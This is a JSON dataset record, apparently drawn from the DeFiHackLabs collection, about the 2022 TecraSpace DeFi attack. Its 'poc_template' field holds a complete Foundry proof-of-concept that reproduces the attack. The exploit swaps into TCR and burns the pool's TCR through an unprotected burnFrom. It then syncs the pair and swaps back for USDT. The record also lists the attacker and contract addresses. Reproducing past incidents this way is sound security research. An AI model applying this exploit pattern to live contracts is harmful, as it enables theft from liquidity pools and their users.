@@ -1,0 +1,22 @@
+{
+  "id": "defihack_20220201_tecraspace",
+  "slug": "tecraspace_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "TecraSpace",
+  "attack_date": "2022-02-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "TecraSpace - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n/*\n    @KeyInfo\n    - Total Lost: 639,222 $USDT\n    - Attacker: https://etherscan.io/address/0xb19b7f59c08ea447f82b587c058ecbf5fde9c299\n    - Attack Contract: https://etherscan.io/address/0x6653d9bcbc28fc5a2f5fb5650af8f2b2e1695a15\n    - Vuln Contract: https://etherscan.io/address/0xe38b72d6595fd3885d1d2f770aa23e94757f91a1\n    - Attack Tx: https://app.blocksec.com/explorer/tx/eth/0x81e9918e248d14d78ff7b697355fd9f456c6d7881486ed14fdfb69db16631154\n*/\ninterface IUSDTInterface {\n    function approve(address spender, uint256 value) external;\n}\n\ninterface ITcrInterface {\n    function burnFrom(address from, uint256 amount) external;\n    function approve(address spender, uint256 amount) external;\n}\n\ninterface IUNIswapV2 {\n    function swapExactETHForTokens(\n        uint256 amountOutMin,\n        address[] calldata path,\n        address to,\n        uint256 deadline\n    ) external payable;\n    function swapExactTokensForTokens(\n        uint256 amountIn,\n        uint256 amountOutMin,\n        address[] calldata path,\n        address to,\n        uint256 deadline\n    ) external;\n}\n\ninterface IPairPoolInterface {\n    function sync() external;\n}\n\ncontract ExploitTest is Test {\n    address TCR = 0xE38B72d6595FD3885d1D2F770aa23E94757F91a1;\n    address usdt = 0xdAC17F958D2ee523a2206206994597C13D831ec7;\n    address route = 0x7a250d5630B4cF539739dF2C5dAcb4c659F2488D;\n    address weth = 0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2;\n    address pool = 0x420725A69E79EEffB000F98Ccd78a52369b6C5d4;\n    uint256 constant MAX = type(uint256).max;\n\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"mainnet\", 14_139_082 - 1);\n        cheats.label(address(usdt), \"USDT\");\n        cheats.label(address(TCR), \"TCR\");\n        cheats.label(address(route), \"UniswapRoute\");\n        cheats.label(address(weth), \"WETH\");\n        cheats.label(address(pool), \"PairPool\");\n        deal(address(this), 0.04 ether);\n    }\n\n    function testExploit() external {\n        IUSDTInterface(usdt).approve(route, type(uint256).max);\n        ITcrInterface(TCR).approve(route, type(uint256).max);\n        ITcrInterface(TCR).approve(pool, type(uint256).max);\n\n        emit log_named_decimal_uint(\n            \"Exploiter USDT balance before attack\", IERC20(usdt).balanceOf(address(this)), IERC20(usdt).decimals()\n        );\n        uint256 wethAmount = address(this).balance;\n        address[] memory path = new address[](3);\n        path[0] = weth;\n        path[1] = usdt;\n        path[2] = TCR;\n        uint256 deadline = block.timestamp + 24 hours;\n\n        IUNIswapV2(route).swapExactETHForTokens{value: wethAmount}(1, path, address(this), deadline);\n        uint256 poolTCRbalance = IERC20(TCR).balanceOf(pool);\n        ITcrInterface(TCR).burnFrom(pool, poolTCRbalance - 100_000_000);\n        uint256 attackerTCRbalance = IERC20(TCR).balanceOf(address(this));\n        IPairPoolInterface(pool).sync();\n        address[] memory path2 = new address[](2);\n        path2[0] = TCR;\n        path2[1] = usdt;\n        IUNIswapV2(route).swapExactTokensForTokens(attackerTCRbalance, 1, path2, address(this), deadline);\n\n        emit log_named_decimal_uint(\n            \"Exploiter USDT balance after attack\", IERC20(usdt).balanceOf(address(this)), IERC20(usdt).decimals()\n        );\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2022-02/TecraSpace_exp.sol",
+    "is_unlisted": true
+  }
+}
